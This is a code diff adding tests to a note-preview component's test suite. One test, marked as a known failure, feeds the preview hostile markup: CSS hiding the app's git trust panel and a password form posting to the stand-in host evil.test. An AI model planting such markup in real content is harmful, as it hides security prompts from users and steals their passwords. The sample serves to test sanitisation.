@@ -649,6 +649,24 @@ describe("Preview — librerie pesanti caricate solo se servono", () => {
   });
 });
 
+// A note's CSS must not reach the app's own panels (e.g. hide the "trust this folder?" question).
+describe("Preview — stile e moduli scritti in una nota", () => {
+  it.fails("drops <style> and <form>, keeps the text around them", async () => {
+    const { container } = show(
+      'Prima\n\n<style>.git-panel{display:none}</style>\n\n<form action="https://evil.test"><input type="password"></form>\n\nDopo'
+    );
+    await waitFor(() => expect(container.textContent).toContain("Dopo"));
+    expect(container.textContent).toContain("Prima");
+    expect(container.querySelector("style")).toBeNull();
+    expect(container.querySelector("form")).toBeNull();
+  });
+
+  it("keeps inline colours", async () => {
+    const { container } = show('<span style="color: red">rosso</span>');
+    await waitFor(() => expect(container.querySelector("span")?.style.color).toBe("red"));
+  });
+});
+
 describe("Preview — caselle dei task", () => {
   it("a task of an embedded note is not clickable and takes no index", async () => {
     const toggled: number[] = [];
